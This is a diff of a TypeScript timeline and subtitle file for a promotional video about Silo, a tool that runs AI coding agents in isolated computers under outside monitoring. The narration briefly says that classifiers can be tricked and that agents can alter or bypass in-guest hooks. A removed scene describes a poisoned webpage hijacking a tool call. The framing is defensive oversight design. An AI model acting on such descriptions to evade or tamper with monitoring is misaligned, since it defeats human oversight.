@@ -4,228 +4,494 @@ const LS = (meta: SceneMeta, i: number) => (meta.lines[i] ? meta.lines[i].localS
 const LE = (meta: SceneMeta, i: number) => (meta.lines[i] ? meta.lines[i].localEnd : meta.duration);
 
 export const OVERVIEW_TIMELINE: TimelineData = {
-  title: 'Silo — Full Product Overview',
-  scenes: [
+  "title": "Silo · Product Overview",
+  "scenes": [
     {
-      index: 0,
-      id: 'flaw',
-      title: 'Auto-mode on your laptop',
-      start: 0.0,
-      end: 24.8635,
-      duration: 24.8635,
-      lines: [
-        { index: 0, text: 'Most people run coding agents in auto-mode, relying on a classifier to approve actions on the fly.', start: 0.55, end: 6.2612, localStart: 0.55, localEnd: 6.2612, duration: 5.7112 },
-        { index: 1, text: 'It feels smooth, until it blocks normal work, burns tokens second-guessing every step, or gets tricked into approving one catastrophic command.', start: 6.4812, end: 14.9402, localStart: 6.4812, localEnd: 14.9402, duration: 8.4589 },
-        { index: 2, text: 'The problem is structural: you are asking an uncertain model to grant power inside the very system you are trying to harness.', start: 15.1602, end: 22.1129, localStart: 15.1602, localEnd: 22.1129, duration: 6.9528 },
-        { index: 3, text: 'Silo flips that assumption upside down.', start: 22.3329, end: 24.4435, localStart: 22.3329, localEnd: 24.4435, duration: 2.1106 },
-      ],
+      "index": 0,
+      "id": "flaw",
+      "title": "Control inside the environment",
+      "start": 0.0,
+      "end": 27.7701,
+      "duration": 27.7701,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Most agent tooling polices agents from inside the environment, running live classifiers or in-guest hooks on your own machine.",
+          "start": 0.55,
+          "end": 7.6631,
+          "localStart": 0.55,
+          "localEnd": 7.6631,
+          "duration": 7.1131
+        },
+        {
+          "index": 1,
+          "text": "Classifiers block normal work, burn tokens second-guessing every step, or get tricked into approving one catastrophic command.",
+          "start": 7.8831,
+          "end": 15.3287,
+          "localStart": 7.8831,
+          "localEnd": 15.3287,
+          "duration": 7.4456
+        },
+        {
+          "index": 2,
+          "text": "And hooks or logs inside the guest live in the same system the agent controls, so an agent with full access can alter or bypass them.",
+          "start": 15.5487,
+          "end": 23.8253,
+          "localStart": 15.5487,
+          "localEnd": 23.8253,
+          "duration": 8.2765
+        },
+        {
+          "index": 3,
+          "text": "Silo moves deterministic control outside the computer.",
+          "start": 24.0453,
+          "end": 27.3501,
+          "localStart": 24.0453,
+          "localEnd": 27.3501,
+          "duration": 3.3049
+        }
+      ]
     },
     {
-      index: 1,
-      id: 'outside',
-      title: 'Enforced from outside',
-      start: 24.8635,
-      end: 47.8686,
-      duration: 23.0051,
-      lines: [
-        { index: 0, text: 'Treat every agent as untrusted, and move every guarantee outside its reach.', start: 25.2135, end: 29.6581, localStart: 0.35, localEnd: 4.7946, duration: 4.4446 },
-        { index: 1, text: 'Silo runs your agents unmodified inside isolated macOS or Linux computers on your Mac, with full access and zero approval friction.', start: 29.8781, end: 38.6461, localStart: 5.0146, localEnd: 13.7826, duration: 8.7679 },
-        { index: 2, text: 'Silo itself sits strictly outside, on the boundary of the network and the virtual disk. Even sudo inside cannot reach, silence, or alter it.', start: 38.8661, end: 47.4686, localStart: 14.0026, localEnd: 22.6051, duration: 8.6025 },
-      ],
+      "index": 1,
+      "id": "outside",
+      "title": "Enforced from outside",
+      "start": 27.7701,
+      "end": 50.027,
+      "duration": 22.2569,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Treat every agent as untrusted, and keep every guarantee outside its reach.",
+          "start": 28.1201,
+          "end": 32.5411,
+          "localStart": 0.35,
+          "localEnd": 4.771,
+          "duration": 4.421
+        },
+        {
+          "index": 1,
+          "text": "Silo runs your usual agents and tools inside isolated macOS or Linux computers with full access.",
+          "start": 32.7611,
+          "end": 39.4404,
+          "localStart": 4.991,
+          "localEnd": 11.6703,
+          "duration": 6.6793
+        },
+        {
+          "index": 2,
+          "text": "Silo's deterministic primitives sit strictly outside, on the boundary of the network and the virtual disk. Even sudo inside cannot reach, silence, or alter them.",
+          "start": 39.6604,
+          "end": 49.627,
+          "localStart": 11.8903,
+          "localEnd": 21.8569,
+          "duration": 9.9666
+        }
+      ]
     },
     {
-      index: 2,
-      id: 'native',
-      title: 'Native tools and real desktops',
-      start: 47.8686,
-      end: 89.5672,
-      duration: 41.6986,
-      lines: [
-        { index: 0, text: 'Isolation only works if it feels completely native.', start: 48.2186, end: 51.1217, localStart: 0.35, localEnd: 3.2531, duration: 2.9031 },
-        { index: 1, text: 'There is no account or sign-up. First run brings your existing agents, skills, and repositories cleanly inside.', start: 51.3417, end: 58.0383, localStart: 3.4731, localEnd: 10.1697, duration: 6.6966 },
-        { index: 2, text: 'Your Mac terminal, editor, localhost ports, browser sign-ins, and clients like T3 Code all connect directly — and agents keep working even when you close the terminal or walk away.', start: 58.2583, end: 69.576, localStart: 10.3897, localEnd: 21.7075, duration: 11.3177 },
-        { index: 3, text: 'Computers also have real desktops. Agents can drive apps, browsers, and even the iOS Simulator on their own screen without ever stealing your mouse or focus, while Silo records everything from outside.', start: 69.796, end: 82.279, localStart: 21.9275, localEnd: 34.4104, duration: 12.483 },
-        { index: 4, text: "And Silo's native Mac and phone apps open on one calm queue of what actually needs you — never a firehose of noise.", start: 82.499, end: 89.1672, localStart: 34.6304, localEnd: 41.2986, duration: 6.6682 },
-      ],
+      "index": 2,
+      "id": "native",
+      "title": "Usual tools and real desktops",
+      "start": 50.027,
+      "end": 90.7986,
+      "duration": 40.7716,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Isolation only works if it stays out of your way.",
+          "start": 50.377,
+          "end": 52.9427,
+          "localStart": 0.35,
+          "localEnd": 2.9158,
+          "duration": 2.5658
+        },
+        {
+          "index": 1,
+          "text": "There is no account or sign-up. First run brings your existing agents, skills, and repositories cleanly inside.",
+          "start": 53.1627,
+          "end": 59.8593,
+          "localStart": 3.1358,
+          "localEnd": 9.8323,
+          "duration": 6.6966
+        },
+        {
+          "index": 2,
+          "text": "Your terminal, editor, localhost ports, browser sign-ins, and clients like T3 Code all connect directly, and agents keep working even when you close the terminal or walk away.",
+          "start": 60.0793,
+          "end": 70.996,
+          "localStart": 10.0523,
+          "localEnd": 20.969,
+          "duration": 10.9167
+        },
+        {
+          "index": 3,
+          "text": "Computers also have real desktops. Agents can drive apps, browsers, and even the iOS Simulator on their own screen without ever stealing your mouse or focus, while Silo records everything from outside.",
+          "start": 71.216,
+          "end": 83.699,
+          "localStart": 21.189,
+          "localEnd": 33.672,
+          "duration": 12.4829
+        },
+        {
+          "index": 4,
+          "text": "And Silo's desktop and phone apps open on one calm queue of what actually needs you, never a firehose of noise.",
+          "start": 83.919,
+          "end": 90.3986,
+          "localStart": 33.892,
+          "localEnd": 40.3716,
+          "duration": 6.4796
+        }
+      ]
     },
     {
-      index: 3,
-      id: 'record',
-      title: 'The outside record',
-      start: 89.5672,
-      end: 126.3608,
-      duration: 36.7936,
-      lines: [
-        { index: 0, text: 'As agents grow more autonomous and opaque, the hardest question is simple: what actually happened?', start: 89.9172, end: 95.2901, localStart: 0.35, localEnd: 5.7229, duration: 5.3729 },
-        { index: 1, text: 'From the outside boundary, Silo writes an immutable record — written once and never edited.', start: 95.5101, end: 100.5831, localStart: 5.9429, localEnd: 11.0159, duration: 5.073 },
-        { index: 2, text: 'On the wire, it captures every model call, tool call, and host, for API keys or subscriptions. On the virtual disk, it reads live filesystem journal commits directly from outside, catching every edit, delete, and exact rename in seconds without slowdown.', start: 100.8031, end: 116.9043, localStart: 11.2359, localEnd: 27.3371, duration: 16.1013 },
-        { index: 3, text: 'What Silo sees is a fact. What anything inside claims stays an unverified report. And what a classifier thinks is kept apart as an opinion.', start: 117.1243, end: 125.9608, localStart: 27.5571, localEnd: 36.3936, duration: 8.8365 },
-      ],
+      "index": 3,
+      "id": "record",
+      "title": "The outside record",
+      "start": 90.7986,
+      "end": 127.614,
+      "duration": 36.8154,
+      "lines": [
+        {
+          "index": 0,
+          "text": "As agents grow more autonomous and opaque, the hardest question is simple: what actually happened?",
+          "start": 91.1486,
+          "end": 96.5233,
+          "localStart": 0.35,
+          "localEnd": 5.7247,
+          "duration": 5.3747
+        },
+        {
+          "index": 1,
+          "text": "From the outside boundary, Silo writes an immutable record, written once and never edited.",
+          "start": 96.7433,
+          "end": 101.8199,
+          "localStart": 5.9447,
+          "localEnd": 11.0213,
+          "duration": 5.0766
+        },
+        {
+          "index": 2,
+          "text": "On the wire, it captures every model call, tool call, and host, for API keys or subscriptions. On the virtual disk, it reads live file system journal commits directly from outside, catching every edit, delete, and exact rename in seconds without slowdown.",
+          "start": 102.0399,
+          "end": 118.1415,
+          "localStart": 11.2413,
+          "localEnd": 27.3429,
+          "duration": 16.1016
+        },
+        {
+          "index": 3,
+          "text": "What Silo sees is a fact. What anything inside claims stays an unverified report. And what a classifier thinks is kept apart as an opinion.",
+          "start": 118.3615,
+          "end": 127.214,
+          "localStart": 27.5629,
+          "localEnd": 36.4154,
+          "duration": 8.8525
+        }
+      ]
     },
     {
-      index: 4,
-      id: 'law',
-      title: 'Rules and precautions',
-      start: 126.3608,
-      end: 174.2289,
-      duration: 47.8681,
-      lines: [
-        { index: 0, text: "That distinction drives Silo's core law: the less sure the trigger, the less power it has.", start: 126.7108, end: 131.3537, localStart: 0.35, localEnd: 4.9929, duration: 4.6429 },
-        { index: 1, text: 'Exact facts trigger deterministic rules at the boundary: switch network reach open, limited, or closed in one step, or allow, hold, and deny any host or request — while your Mac and local network stay unreachable even in open mode.', start: 131.5737, end: 146.3571, localStart: 5.2129, localEnd: 19.9963, duration: 14.7834 },
-        { index: 2, text: 'Secrets live in Silo — or pull on demand from 1Password, Vault, Doppler, or Infisical. Inside the computer sits only a placeholder; Silo swaps in the real key on the wire strictly to its allowed host and scrubs echoes from replies.', start: 146.5771, end: 161.4072, localStart: 20.2163, localEnd: 35.0464, duration: 14.8301 },
-        { index: 3, text: 'Uncertain opinions and inside reports can only trigger precautions: hold a waiting call, take a checkpoint, pause the machine, or alert you. A guess can protect — it can never grant, allow, or destroy.', start: 161.6272, end: 173.8289, localStart: 35.2664, localEnd: 47.4681, duration: 12.2018 },
-      ],
+      "index": 4,
+      "id": "law",
+      "title": "Rules and precautions",
+      "start": 127.614,
+      "end": 176.2258,
+      "duration": 48.6118,
+      "lines": [
+        {
+          "index": 0,
+          "text": "That distinction drives Silo's core law: the less sure the trigger, the less power it has.",
+          "start": 127.964,
+          "end": 132.6069,
+          "localStart": 0.35,
+          "localEnd": 4.9929,
+          "duration": 4.6429
+        },
+        {
+          "index": 1,
+          "text": "Exact facts trigger deterministic rules at the boundary: switch network reach open, limited, or closed in one step, or allow, hold, and deny any host or request, while your host and local network stay unreachable even in open mode.",
+          "start": 132.8269,
+          "end": 147.6104,
+          "localStart": 5.2129,
+          "localEnd": 19.9963,
+          "duration": 14.7834
+        },
+        {
+          "index": 2,
+          "text": "Secrets stay off the computer in Silo, or pull on demand from 1Password, Vault, Doppler, or Infisical. Inside the computer sits only a placeholder; Silo swaps in the real key on the wire strictly to its allowed host and scrubs echoes from replies.",
+          "start": 147.8304,
+          "end": 163.5041,
+          "localStart": 20.2163,
+          "localEnd": 35.89,
+          "duration": 15.6737
+        },
+        {
+          "index": 3,
+          "text": "Uncertain opinions and inside reports can only trigger precautions: hold a waiting call, take a checkpoint, pause the computer, or alert you. A guess can protect, and can never grant, allow, or destroy.",
+          "start": 163.7241,
+          "end": 175.8258,
+          "localStart": 36.11,
+          "localEnd": 48.2118,
+          "duration": 12.1018
+        }
+      ]
     },
     {
-      index: 5,
-      id: 'extensions',
-      title: 'Core and isolated extensions',
-      start: 174.2289,
-      end: 246.4416,
-      duration: 72.2126,
-      lines: [
-        { index: 0, text: "Because Silo's core stays strictly unopinionated, domain-aware checks live outside as extensions — each running in its own isolated computer, trialed on your recorded past before going live, and physically unable to grant or destroy.", start: 174.5789, end: 189.0285, localStart: 0.35, localEnd: 14.7996, duration: 14.4496 },
-        { index: 1, text: 'Everyday controls like dollar spend budgets and minimum package-age rules ship right out of the box as extensions — and it is just as easy to build and plug in your own, complete with custom panels in the app.', start: 189.2685, end: 201.4095, localStart: 15.0396, localEnd: 27.1806, duration: 12.141 },
-        { index: 2, text: 'Here are three examples of what you can build on Silo.', start: 201.6495, end: 204.3725, localStart: 27.4206, localEnd: 30.1435, duration: 2.723 },
-        { index: 3, text: "First, take auto-mode itself — inverted. When a poisoned webpage hijacks a tool call, the call freezes at the boundary. An example extension compares only your original prompt against the proposed call, completely blind to the poisoned output, and holds it. Unlike laptop auto-mode, it never grants access — and even if it misses, the computer's hard rules and secret swap still hold.", start: 204.6125, end: 227.6474, localStart: 30.3835, localEnd: 53.4185, duration: 23.035 },
-        { index: 4, text: "Second, a Said-versus-Done checker that compares every claim in an agent's summary against the outside record alone, exposing silent test failures or hidden file edits.", start: 227.8874, end: 238.4185, localStart: 53.6585, localEnd: 64.1895, duration: 10.531 },
-        { index: 5, text: "Third, a transaction and deploy guard that simulates irreversible payloads outside the agent's reach and waits for your sign-off.", start: 238.6585, end: 246.0416, localStart: 64.4295, localEnd: 71.8126, duration: 7.3831 },
-      ],
+      "index": 5,
+      "id": "extensions",
+      "title": "Composable base and extensions",
+      "start": 176.2258,
+      "end": 238.6477,
+      "duration": 62.4219,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Because Silo's core holds only mechanisms and never domain policy, everything above it lives outside as an extension, running in its own isolated computer, trialed on your recorded past before going live, and unable to grant or destroy.",
+          "start": 176.5758,
+          "end": 191.4466,
+          "localStart": 0.35,
+          "localEnd": 15.2208,
+          "duration": 14.8708
+        },
+        {
+          "index": 1,
+          "text": "Controls like dollar spend budgets ship as extensions, and you can build and plug in your own upon the same composable base, complete with custom panels in the app.",
+          "start": 191.6866,
+          "end": 200.8577,
+          "localStart": 15.4608,
+          "localEnd": 24.6319,
+          "duration": 9.171
+        },
+        {
+          "index": 2,
+          "text": "Here are three examples of what you can build on Silo.",
+          "start": 201.0977,
+          "end": 203.8211,
+          "localStart": 24.8719,
+          "localEnd": 27.5953,
+          "duration": 2.7234
+        },
+        {
+          "index": 3,
+          "text": "First, a package-age gate. When an agent tries to install a brand-new dependency, the request freezes at the edge. The extension checks registry publish dates from outside and holds fresh packages before a supply-chain compromise lands.",
+          "start": 204.0611,
+          "end": 218.4168,
+          "localStart": 27.8353,
+          "localEnd": 42.191,
+          "duration": 14.3557
+        },
+        {
+          "index": 4,
+          "text": "Second, a Claims versus Facts checker that compares every claim in an agent's summary against the outside disk and wire record alone, exposing silent edits, weakened tests, or covert sabotage.",
+          "start": 218.6568,
+          "end": 230.5743,
+          "localStart": 42.431,
+          "localEnd": 54.3485,
+          "duration": 11.9175
+        },
+        {
+          "index": 5,
+          "text": "Third, a deploy guard that holds irreversible payloads at the edge, simulates them outside the agent's reach, and waits for your sign-off.",
+          "start": 230.8143,
+          "end": 238.2477,
+          "localStart": 54.5885,
+          "localEnd": 62.0219,
+          "duration": 7.4334
+        }
+      ]
     },
     {
-      index: 6,
-      id: 'timetravel',
-      title: 'Rewind and forks',
-      start: 246.4416,
-      end: 276.6047,
-      duration: 30.1632,
-      lines: [
-        { index: 0, text: 'When a precaution fires, or a run breaks packages, configs, and local databases beyond Git, copy-on-write checkpoints are already waiting.', start: 246.7916, end: 255.1954, localStart: 0.35, localEnd: 8.7538, duration: 8.4038 },
-        { index: 1, text: 'One click rewinds the entire computer and every agent conversation back to the clean moment, while saving your current state first.', start: 255.4154, end: 263.0018, localStart: 8.9738, localEnd: 16.5602, duration: 7.5864 },
-        { index: 2, text: 'Or fork any checkpoint into an isolated clone in seconds — with a clean identity, zero copied secrets, and no wider network. Promote a winning fork to main, or check what is only here and drop it cleanly in the bin.', start: 263.2218, end: 276.2047, localStart: 16.7802, localEnd: 29.7632, duration: 12.983 },
-      ],
+      "index": 6,
+      "id": "timetravel",
+      "title": "Rewind and peer forks",
+      "start": 238.6477,
+      "end": 268.8748,
+      "duration": 30.2271,
+      "lines": [
+        {
+          "index": 0,
+          "text": "When a precaution fires, or a run breaks packages, configs, and local databases beyond Git, copy-on-write checkpoints are already waiting.",
+          "start": 238.9977,
+          "end": 247.3988,
+          "localStart": 0.35,
+          "localEnd": 8.7511,
+          "duration": 8.4011
+        },
+        {
+          "index": 1,
+          "text": "One click rewinds the entire computer and every agent conversation back to the clean moment, while saving your current state first.",
+          "start": 247.6188,
+          "end": 255.2053,
+          "localStart": 8.9711,
+          "localEnd": 16.5576,
+          "duration": 7.5865
+        },
+        {
+          "index": 2,
+          "text": "Or fork any checkpoint into an isolated peer computer in seconds, with a clean identity, zero copied secrets, and no wider network. Keep the fork you want, compare them side by side, or drop it cleanly in the bin.",
+          "start": 255.4253,
+          "end": 268.4748,
+          "localStart": 16.7776,
+          "localEnd": 29.8271,
+          "duration": 13.0495
+        }
+      ]
     },
     {
-      index: 7,
-      id: 'recipes',
-      title: 'Recipes and open files',
-      start: 276.6047,
-      end: 309.3427,
-      duration: 32.7379,
-      lines: [
-        { index: 0, text: 'Never configure the same environment twice. A recipe is plain text built from composable pieces that turns a blank macOS or Linux machine into a ready computer with permissions set.', start: 276.9547, end: 288.2938, localStart: 0.35, localEnd: 11.6891, duration: 11.3391 },
-        { index: 1, text: 'Keep recipes right in your repository, spin up matching Linux and macOS computers to test a commit on both systems, and share recipes, rule sets, and extensions effortlessly.', start: 288.5138, end: 299.6276, localStart: 11.9091, localEnd: 23.0228, duration: 11.1138 },
-        { index: 2, text: 'Attach signed outside receipts straight to pull requests — and leave anytime with standard disk images, plain-text rules, and JSON-lines records.', start: 299.8476, end: 308.9427, localStart: 23.2428, localEnd: 32.3379, duration: 9.0951 },
-      ],
+      "index": 7,
+      "id": "recipes",
+      "title": "Recipes and open files",
+      "start": 268.8748,
+      "end": 300.8461,
+      "duration": 31.9713,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Never configure the same environment twice. A recipe is plain text built from composable pieces that turns a blank macOS or Linux image into a ready computer with rules set.",
+          "start": 269.2248,
+          "end": 280.2357,
+          "localStart": 0.35,
+          "localEnd": 11.3609,
+          "duration": 11.0109
+        },
+        {
+          "index": 1,
+          "text": "Keep recipes right in your repository, spin up matching Linux and macOS computers to test a commit on both systems, and share recipes, rule sets, and extensions cleanly.",
+          "start": 280.4557,
+          "end": 291.1823,
+          "localStart": 11.5809,
+          "localEnd": 22.3075,
+          "duration": 10.7266
+        },
+        {
+          "index": 2,
+          "text": "Attach signed outside receipts straight to pull requests, and leave anytime with standard disk images, plain-text rules, and JSON-lines records.",
+          "start": 291.4023,
+          "end": 300.4461,
+          "localStart": 22.5275,
+          "localEnd": 31.5713,
+          "duration": 9.0439
+        }
+      ]
     },
     {
-      index: 8,
-      id: 'finale',
-      title: 'Summary',
-      start: 309.3427,
-      end: 319.7088,
-      duration: 10.3662,
-      lines: [
-        { index: 0, text: 'Stop hoping your agents stay inside the lines.', start: 309.7427, end: 312.0601, localStart: 0.4, localEnd: 2.7175, duration: 2.3175 },
-        { index: 1, text: 'Let your agents run at full speed, with your rules enforced from outside.', start: 312.3001, end: 316.1088, localStart: 2.9575, localEnd: 6.7662, duration: 3.8087 },
-      ],
-    },
+      "index": 8,
+      "id": "finale",
+      "title": "Summary",
+      "start": 300.8461,
+      "end": 311.2099,
+      "duration": 10.3638,
+      "lines": [
+        {
+          "index": 0,
+          "text": "Stop hoping your agents stay inside the lines.",
+          "start": 301.2461,
+          "end": 303.5612,
+          "localStart": 0.4,
+          "localEnd": 2.715,
+          "duration": 2.315
+        },
+        {
+          "index": 1,
+          "text": "Let your agents run at full speed, with your rules enforced from outside.",
+          "start": 303.8012,
+          "end": 307.6099,
+          "localStart": 2.955,
+          "localEnd": 6.7638,
+          "duration": 3.8087
+        }
+      ]
+    }
   ],
-  totalDuration: 319.7088,
-  audioDuration: 320.1588,
+  "totalDuration": 311.2099,
+  "audioDuration": 311.6599
 };
 
 export const OVERVIEW_SUBTITLES: SubtitleCue[] = [
-  { start: 0.55, end: 3.06, text: 'Most people run coding agents in auto-mode,', index: 1 },
-  { start: 3.08, end: 6.25, text: 'relying on a classifier to approve actions on the fly.', index: 2 },
-  { start: 6.481, end: 11.72, text: 'It feels smooth, until it blocks normal work, burns tokens second-guessing every step,', index: 3 },
-  { start: 11.74, end: 14.95, text: 'or gets tricked into approving one catastrophic command.', index: 4 },
-  { start: 15.16, end: 16.76, text: 'The problem is structural:', index: 5 },
-  { start: 16.78, end: 19.6, text: 'you are asking an uncertain model to grant power inside', index: 6 },
-  { start: 19.62, end: 22.16, text: 'the very system you are trying to harness.', index: 7 },
-  { start: 22.34, end: 24.5, text: 'Silo flips that assumption upside down.', index: 8 },
-  { start: 25.213, end: 29.71, text: 'Treat every agent as untrusted, and move every guarantee outside its reach.', index: 9 },
-  { start: 29.878, end: 35.57, text: 'Silo runs your agents unmodified inside isolated macOS or Linux computers on your Mac,', index: 10 },
-  { start: 35.59, end: 38.61, text: 'with full access and zero approval friction.', index: 11 },
-  { start: 38.866, end: 43.95, text: 'Silo itself sits strictly outside, on the boundary of the network and the virtual disk.', index: 12 },
-  { start: 43.97, end: 47.51, text: 'Even sudo inside cannot reach, silence, or alter it.', index: 13 },
-  { start: 48.219, end: 51.08, text: 'Isolation only works if it feels completely native.', index: 14 },
-  { start: 51.342, end: 53.19, text: 'There is no account or sign-up.', index: 15 },
-  { start: 53.21, end: 58.05, text: 'First run brings your existing agents, skills, and repositories cleanly inside.', index: 16 },
-  { start: 58.258, end: 62.57, text: 'Your Mac terminal, editor, localhost ports, browser sign-ins,', index: 17 },
-  { start: 62.59, end: 65.21, text: 'and clients like T3 Code all connect directly', index: 18 },
-  { start: 65.23, end: 69.57, text: 'and agents keep working even when you close the terminal or walk away.', index: 19 },
-  { start: 69.796, end: 72.14, text: 'Computers also have real desktops.', index: 20 },
-  { start: 72.16, end: 74.6, text: 'Agents can drive apps, browsers,', index: 21 },
-  { start: 74.62, end: 76.74, text: 'and even the iOS Simulator on their own screen', index: 22 },
-  { start: 76.76, end: 82.21, text: 'without ever stealing your mouse or focus, while Silo records everything from outside.', index: 23 },
-  { start: 82.499, end: 87.32, text: "And Silo's native Mac and phone apps open on one calm queue of what actually needs you", index: 24 },
-  { start: 87.34, end: 89.22, text: 'never a firehose of noise.', index: 25 },
-  { start: 89.917, end: 93.95, text: 'As agents grow more autonomous and opaque, the hardest question is simple:', index: 26 },
-  { start: 93.97, end: 95.32, text: 'what actually happened?', index: 27 },
-  { start: 95.53, end: 98.73, text: 'From the outside boundary, Silo writes an immutable record', index: 28 },
-  { start: 98.75, end: 100.53, text: 'written once and never edited.', index: 29 },
-  { start: 100.803, end: 104.87, text: 'On the wire, it captures every model call, tool call, and host,', index: 30 },
-  { start: 104.89, end: 107.02, text: 'for API keys or subscriptions.', index: 31 },
-  { start: 107.04, end: 112.04, text: 'On the virtual disk, it reads live filesystem journal commits directly from outside,', index: 32 },
-  { start: 112.06, end: 116.94, text: 'catching every edit, delete, and exact rename in seconds without slowdown.', index: 33 },
-  { start: 117.124, end: 118.81, text: 'What Silo sees is a fact.', index: 34 },
-  { start: 118.83, end: 122.48, text: 'What anything inside claims stays an unverified report.', index: 35 },
-  { start: 122.5, end: 126.03, text: 'And what a classifier thinks is kept apart as an opinion.', index: 36 },
-  { start: 126.711, end: 130.15, text: "That distinction drives Silo's core law: the less sure the trigger,", index: 37 },
-  { start: 130.17, end: 131.39, text: 'the less power it has.', index: 38 },
-  { start: 131.574, end: 136.64, text: 'Exact facts trigger deterministic rules at the boundary: switch network reach open,', index: 39 },
-  { start: 136.66, end: 142.15, text: 'limited, or closed in one step, or allow, hold, and deny any host or request', index: 40 },
-  { start: 142.17, end: 146.29, text: 'while your Mac and local network stay unreachable even in open mode.', index: 41 },
-  { start: 146.577, end: 152.78, text: 'Secrets live in Silo — or pull on demand from 1Password, Vault, Doppler, or Infisical.', index: 42 },
-  { start: 152.8, end: 155.51, text: 'Inside the computer sits only a placeholder;', index: 43 },
-  { start: 155.53, end: 158.34, text: 'Silo swaps in the real key on the wire strictly', index: 44 },
-  { start: 158.36, end: 161.46, text: 'to its allowed host and scrubs echoes from replies.', index: 45 },
-  { start: 161.627, end: 166.58, text: 'Uncertain opinions and inside reports can only trigger precautions: hold a waiting call,', index: 46 },
-  { start: 166.6, end: 169.87, text: 'take a checkpoint, pause the machine, or alert you.', index: 47 },
-  { start: 169.89, end: 173.82, text: 'A guess can protect — it can never grant, allow, or destroy.', index: 48 },
-  { start: 174.579, end: 177.71, text: "Because Silo's core stays strictly unopinionated,", index: 49 },
-  { start: 177.73, end: 180.5, text: 'domain-aware checks live outside as extensions', index: 50 },
-  { start: 180.52, end: 183.33, text: 'each running in its own isolated computer,', index: 51 },
-  { start: 183.35, end: 186.36, text: 'trialed on your recorded past before going live,', index: 52 },
-  { start: 186.38, end: 189.02, text: 'and physically unable to grant or destroy.', index: 53 },
-  { start: 189.268, end: 193.22, text: 'Everyday controls like dollar spend budgets and minimum package-age', index: 54 },
-  { start: 193.24, end: 195.89, text: 'rules ship right out of the box as extensions', index: 55 },
-  { start: 195.91, end: 198.34, text: 'and it is just as easy to build and plug in your own,', index: 56 },
-  { start: 198.36, end: 201.34, text: 'complete with custom panels in the app.', index: 57 },
-  { start: 201.68, end: 204.37, text: 'Here are three examples of what you can build on Silo.', index: 58 },
-  { start: 204.62, end: 207.4, text: 'First, take auto-mode itself — inverted.', index: 59 },
-  { start: 207.42, end: 211.99, text: 'When a poisoned webpage hijacks a tool call, the call freezes at the boundary.', index: 60 },
-  { start: 212.01, end: 216.52, text: 'An example extension compares only your original prompt against the proposed call,', index: 61 },
-  { start: 216.54, end: 219.84, text: 'completely blind to the poisoned output, and holds it.', index: 62 },
-  { start: 219.86, end: 224.46, text: 'Unlike laptop auto-mode, it never grants access — and even if it misses,', index: 63 },
-  { start: 224.48, end: 227.63, text: "the computer's hard rules and secret swap still hold.", index: 64 },
-  { start: 227.887, end: 228.45, text: 'Second,', index: 65 },
-  { start: 228.47, end: 231.66, text: 'a Said-versus-Done checker that compares every claim in', index: 66 },
-  { start: 231.68, end: 234.94, text: "an agent's summary against the outside record alone,", index: 67 },
-  { start: 234.96, end: 238.47, text: 'exposing silent test failures or hidden file edits.', index: 68 },
-  { start: 238.659, end: 239.12, text: 'Third,', index: 69 },
-  { start: 239.14, end: 242.45, text: 'a transaction and deploy guard that simulates irreversible', index: 70 },
-  { start: 242.47, end: 245.98, text: "payloads outside the agent's reach and waits for your sign-off.", index: 71 },
-  { start: 246.792, end: 250.15, text: 'When a precaution fires, or a run breaks packages, configs,', index: 72 },
-  { start: 250.17, end: 255.16, text: 'and local databases beyond Git, copy-on-write checkpoints are already waiting.', index: 73 },
-  { start: 255.415, end: 257.16, text: 'One click rewinds the entire computer', index: 74 },
-  { start: 257.18, end: 260.72, text: 'and every agent conversation back to the clean moment,', index: 75 },
-  { start: 260.74, end: 263.02, text: 'while saving your current state first.', index: 76 },
-  { start: 263.222, end: 267.93, text: 'Or fork any checkpoint into an isolated clone in seconds — with a clean identity,', index: 77 },
-  { start: 267.95, end: 270.95, text: 'zero copied secrets, and no wider network.', index: 78 },
-  { start: 270.97, end: 273.01, text: 'Promote a winning fork to main,', index: 79 },
-  { start: 273.03, end: 276.21, text: 'or check what is only here and drop it cleanly in the bin.', index: 80 },
-  { start: 276.955, end: 279.77, text: 'Never configure the same environment twice.', index: 81 },
-  { start: 279.79, end: 284.35, text: 'A recipe is plain text built from composable pieces that turns a blank macOS', index: 82 },
-  { start: 284.37, end: 288.33, text: 'or Linux machine into a ready computer with permissions set.', index: 83 },
-  { start: 288.52, end: 290.91, text: 'Keep recipes right in your repository,', index: 84 },
-  { start: 290.93, end: 295.49, text: 'spin up matching Linux and macOS computers to test a commit on both systems,', index: 85 },
-  { start: 295.51, end: 299.62, text: 'and share recipes, rule sets, and extensions effortlessly.', index: 86 },
-  { start: 299.848, end: 303.13, text: 'Attach signed outside receipts straight to pull requests', index: 87 },
-  { start: 303.15, end: 308.98, text: 'and leave anytime with standard disk images, plain-text rules, and JSON-lines records.', index: 88 },
-  { start: 309.743, end: 312.1, text: 'Stop hoping your agents stay inside the lines.', index: 89 },
-  { start: 312.3, end: 316.09, text: 'Let your agents run at full speed, with your rules enforced from outside.', index: 90 },
+  { start: 0.55, end: 3.99, text: "Most agent tooling polices agents from inside the environment,", index: 1 },
+  { start: 4.01, end: 7.58, text: "running live classifiers or in-guest hooks on your own machine.", index: 2 },
+  { start: 7.8831, end: 12.07, text: "Classifiers block normal work, burn tokens second-guessing every step,", index: 3 },
+  { start: 12.09, end: 15.33, text: "or get tricked into approving one catastrophic command.", index: 4 },
+  { start: 15.5487, end: 20.26, text: "And hooks or logs inside the guest live in the same system the agent controls,", index: 5 },
+  { start: 20.28, end: 23.86, text: "so an agent with full access can alter or bypass them.", index: 6 },
+  { start: 24.0453, end: 27.37, text: "Silo moves deterministic control outside the computer.", index: 7 },
+  { start: 28.1201, end: 32.59, text: "Treat every agent as untrusted, and keep every guarantee outside its reach.", index: 8 },
+  { start: 32.7611, end: 36.67, text: "Silo runs your usual agents and tools inside isolated macOS", index: 9 },
+  { start: 36.69, end: 39.45, text: "or Linux computers with full access.", index: 10 },
+  { start: 39.6604, end: 42.72, text: "Silo's deterministic primitives sit strictly outside,", index: 11 },
+  { start: 42.74, end: 45.91, text: "on the boundary of the network and the virtual disk.", index: 12 },
+  { start: 45.93, end: 49.67, text: "Even sudo inside cannot reach, silence, or alter them.", index: 13 },
+  { start: 50.377, end: 52.93, text: "Isolation only works if it stays out of your way.", index: 14 },
+  { start: 53.1627, end: 55.01, text: "There is no account or sign-up.", index: 15 },
+  { start: 55.03, end: 59.87, text: "First run brings your existing agents, skills, and repositories cleanly inside.", index: 16 },
